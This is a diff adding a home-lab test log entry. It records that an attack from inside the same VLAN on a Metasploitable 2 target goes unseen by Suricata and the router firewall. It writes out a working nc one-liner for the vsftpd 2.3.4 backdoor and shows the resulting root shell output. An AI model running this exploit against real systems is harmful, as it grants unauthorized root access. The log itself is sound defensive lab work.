@@ -128,3 +128,29 @@ Result: passed. `wget` timed out. Three alerts, 17:47:04 to 17:47:06, all from t
 Notes:
 - The three alerts are the same SYN being retransmitted after the router dropped it (about one second apart). It is actually only one connection attempt.
 - `suricata -T` prints a warning for this rule: "SYN-only to port(s) 22:22 w/o direction specified, disabling for toclient direction". It is harmless, but adding `flow:to_server;` to the rule would silence it. I have not done that yet.
+
+## TC-07: Same-VLAN attacker traffic does not reach Suricata (blind-spot test)
+
+Date: 2026-12-12
+
+Purpose: Check whether an attack sourced from inside VLAN 20 (rather than from Admin, across the router) shows up in Suricata or on the router at all.
+
+Setup:
+- Attacker: `lab-test` (192.168.30.11, VLAN 20)
+- Target: Metasploitable 2 (192.168.30.50, VLAN 20), rolled back to the `clean` snapshot first
+- Same vsftpd 2.3.4 backdoor exploit as INV-04, run identically but instead from `lab-test` over SSH instead of from the laptop
+
+Steps (run from `lab-test`):
+
+    (printf 'USER x:)\r\n'; printf 'PASS x\r\n'; sleep 1) | nc -q1 192.168.30.50 21; sleep 1; (printf 'id\n'; printf 'whoami\n'; sleep 2) | nc -v -q2 192.168.30.50 6200
+
+Expected: the exploit should still work (firewall rules don't touch same-subnet traffic) but Suricata should log nothing and the router should see nothing. I expected this, because neither sits in the path between the two hosts on the same VLAN and Proxmox bridge.
+
+Result: passed (confirmed blind spot).
+- Exploit succeeded: `500 OOPS: priv_sock_get_result`, then `uid=0(root) gid=0(root)` and `root` from the backdoor shell.
+- Suricata `fast.log`, filtered for 192.168.30.11: nothing for this traffic. The same exploit run from the Admin network in INV-04, reliably triggers `GPL ATTACK_RESPONSE id check returned root` (sid 2100498). Here, nothing fired.
+- Router's `vuln: metasploitable2 no outbound` rule counter: unaffected. That rule only matches outbound traffic leaving 192.168.30.50, not traffic arriving at it. The count is Metasploitable’s own background DNS queries.
+
+Notes:
+- See INV-05 for the full write-up of why this happens and what it means.
+- Confirms that the firewall and Suricata only cover traffic that crosses the router. Same-subnet traffic, especially between two VMs on the same Proxmox bridge, is invisible to this setup.
